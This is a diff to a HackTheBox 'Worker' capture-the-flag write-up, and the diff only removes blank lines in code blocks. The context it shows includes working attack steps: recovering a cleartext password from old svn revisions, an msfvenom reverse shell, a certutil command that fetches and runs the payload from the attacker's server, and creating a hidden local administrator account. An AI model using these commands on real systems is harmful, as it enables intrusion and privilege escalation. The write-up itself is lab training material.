@@ -18,7 +18,6 @@ This is my writeup for the Worker machine from HackTheBox.eu and it contains my 
 
 We begin this with a nmap scan.
 ```bash
-
 nmap -p- -T4 -A -v 10.10.10.203
 ```
 
@@ -40,7 +39,6 @@ Apache Subversion (AKA svn) is a version control system (similar to git).
 
 We can use 'svn list' to see what is available on that server and we can use 'svn checkout' to clone the contents locally (I would compare this to how 'git clone' works).
 ```bash
-
 svn list -v svn://worker.htb/
 svn checkout svn://worker.htb/ --quiet
 ```
@@ -62,13 +60,11 @@ However, it is common (on git at least) to cover this up by removing it from the
 SVN allows you to see the history of the repo by using the -r <nr> parameter (-r coming from 'revision'). It appears that we are on revision nr. 5 right now so let's try to see how the older revisions looked.  
 
 ```bash
-
 svn checkout svn://worker.htb/ --quiet -r 4
 ```
 Revision 4 does not have anything interesting. The moved.txt file is not present yet.  
 
 ```bash
-
 svn checkout svn://worker.htb/ --quiet -r 3
 ```
 Revision 3 has a new file: a powershell script named deploy.ps1.  
@@ -78,7 +74,6 @@ This might mean that going a bit further might also reveal the password.
 <img src="/assets/img/HTB/worker/svn_rev3.png" alt="Revision3" class="center-image" />
 
 ```bash
-
 svn checkout svn://worker.htb/ --quiet -r 2
 ```
 Revision 2 has the same powershell script. And as expected, the user's password is available there in cleartext.
@@ -213,7 +208,6 @@ After the initial success in getting some code to be executed as SYSTEM, I tried
 First, I generated a reverse shell by using msfvenom and hosted it on a web server.
 
 ```bash
-
 msfvenom -p windows/shell/reverse_tcp lhost=10.10.14.113 lport=1234 -f exe > test.exe
 python3 -m http.server 8888
 ```
@@ -223,7 +217,6 @@ python3 -m http.server 8888
 Then, I added a new pipeline that would download the reverse shell executable from my server and then run it.  
 For the download, I used certutil instead of cURL this time.
 ```powershell
-
 certutil.exe -urlcache -split -f http://10.10.14.113/test.exe & test.exe
 ```
 
@@ -246,7 +239,6 @@ In this case, the user will also need to be in the correct group to be able to u
 So first, I created the user by running (this should be on a single line but I separated them for visibility)
 
 ```powershell
-
 net user testuser001 5f4dcc3b5aa765d61d8327deb882cf99 /add & 
 net localgroup Administrators testuser001 /add
 ```
@@ -261,7 +253,6 @@ However, I found out that it was too long for Windows so it was rejected.
 I changed that to 'P@ssw0rd' and tried again
 
 ```bash
-
 net user testuser001 P@ssw0rd /add & net localgroup Administrators testuser001 /add
 ```
 
@@ -272,7 +263,6 @@ However, I could not login using WinRM.
 At first, I noticed that I forgot to add it to the 'Remote Management Users' group. I did that by creating another pipeline and running
 
 ```powershell
-
 net localgroup "Remote Management Users" testuser001 /add
 ```
 
@@ -284,7 +274,6 @@ I tried adding it to all the groups that robisl was in but in the end I could no
 After one or two hours of trying to obtain access using the method described above I gave up and just dumped the flag by running
 
 ```powershell
-
 type C:\Users\Administrator\Desktop\root.txt
 ```
 
